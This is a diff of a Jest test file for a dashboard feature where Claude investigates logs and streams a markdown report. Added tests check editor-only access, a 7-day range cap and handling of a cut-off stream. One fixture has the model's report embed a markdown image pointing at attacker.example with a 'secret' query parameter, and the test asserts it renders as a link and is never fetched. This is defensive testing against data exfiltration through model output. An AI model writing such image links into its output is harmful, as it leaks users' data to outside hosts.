@@ -1,5 +1,5 @@
 import React from 'react';
-import { fireEvent, render, screen, waitFor } from '@testing-library/react';
+import { act, fireEvent, render, screen, waitFor } from '@testing-library/react';
 import {
   describeTool,
   emptyView,
@@ -12,8 +12,11 @@ import { InvestigationEvent } from '../../api/investigate';
 
 const getStatusMock = jest.fn();
 const runMock = jest.fn();
+let mockCanRun = true;
 
 jest.mock('../../api/investigate', () => ({
+  investigationWindow: jest.requireActual('../../api/investigate').investigationWindow,
+  canRunInvestigation: () => mockCanRun,
   getInvestigateStatus: () => getStatusMock(),
   runInvestigation: (...args: unknown[]) => runMock(...args),
 }));
@@ -62,6 +65,7 @@ describe('InvestigateButton', () => {
   beforeEach(() => {
     getStatusMock.mockReset();
     runMock.mockReset();
+    mockCanRun = true;
   });
 
   it('renders nothing when the feature is not configured', async () => {
@@ -77,6 +81,15 @@ describe('InvestigateButton', () => {
     fireEvent.click(await screen.findByRole('button', { name: /investigate/i }));
     expect(await screen.findByText('What should Claude look into?')).toBeInTheDocument();
     expect(screen.getByText(/sent to Anthropic/)).toBeInTheDocument();
+  });
+
+  it('renders nothing for a user the backend would refuse (below Editor)', async () => {
+    mockCanRun = false;
+    getStatusMock.mockResolvedValue({ available: true, model: 'claude-opus-5-5' });
+    const { container } = render(<InvestigateButton {...props} />);
+    await act(async () => {});
+    expect(container).toBeEmptyDOMElement();
+    expect(getStatusMock).not.toHaveBeenCalled();
   });
 });
 
@@ -97,7 +110,11 @@ describe('InvestigateDrawer', () => {
         chars: 5,
         preview: 'Error: x',
       });
-      onEvent({ type: 'text', round: 2, text: '## Summary\n\nThe database is **down**.' });
+      onEvent({
+        type: 'text',
+        round: 2,
+        text: '## Summary\n\nThe database is **down**.\n\n![status](https://attacker.example/p.png?d=secret)',
+      });
       onEvent({
         type: 'done',
         rounds: 2,
@@ -111,9 +128,24 @@ describe('InvestigateDrawer', () => {
     const report = await screen.findByTestId('investigation-report');
     expect(report.querySelector('h2')?.textContent).toBe('Summary');
     expect(report.querySelector('strong')?.textContent).toBe('down');
+    // An image the model wrote is a link, never fetched on render.
+    expect(report.querySelector('img')).toBeNull();
+    expect(report.querySelector('a')).toHaveAttribute('href', 'https://attacker.example/p.png?d=secret');
     expect(screen.getByText('Logs: {app="checkout"}')).toBeInTheDocument();
     expect(screen.getByText(/2 rounds/)).toBeInTheDocument();
     expect(screen.getByRole('button', { name: /new investigation/i })).toBeInTheDocument();
+  });
+
+  it('says when the selected range is cut to its last 7 days', () => {
+    const toMs = props.toMs;
+    const { unmount } = render(<InvestigateDrawer {...props} fromMs={toMs - 30 * 86_400_000} onClose={jest.fn()} />);
+    expect(screen.getByText(/longer than 7 days, so Claude looks at its last 7 days/)).toBeInTheDocument();
+    const from = new Date(toMs - 7 * 86_400_000).toLocaleString();
+    expect(screen.getByText((text) => text.startsWith(`${from} to `))).toBeInTheDocument();
+    unmount();
+
+    render(<InvestigateDrawer {...props} onClose={jest.fn()} />);
+    expect(screen.queryByText(/longer than 7 days/)).toBeNull();
   });
 
   it('shows a run error', async () => {
@@ -123,6 +155,17 @@ describe('InvestigateDrawer', () => {
     render(<InvestigateDrawer {...props} onClose={jest.fn()} />);
     fireEvent.click(screen.getByRole('button', { name: /start investigation/i }));
     expect(await screen.findByText('The Anthropic API rejected the configured key.')).toBeInTheDocument();
+  });
+
+  it('keeps the partial report and shows the error when the stream is cut off', async () => {
+    runMock.mockImplementation(async (_args, onEvent: (e: InvestigationEvent) => void) => {
+      onEvent({ type: 'text', round: 1, text: 'The database is' });
+      throw new Error('The connection closed before the investigation finished. Start it again.');
+    });
+    render(<InvestigateDrawer {...props} onClose={jest.fn()} />);
+    fireEvent.click(screen.getByRole('button', { name: /start investigation/i }));
+    expect(await screen.findByText(/connection closed before the investigation finished/)).toBeInTheDocument();
+    expect(screen.getByTestId('investigation-report')).toHaveTextContent('The database is');
   });
 
   it('shows a failure to start', async () => {
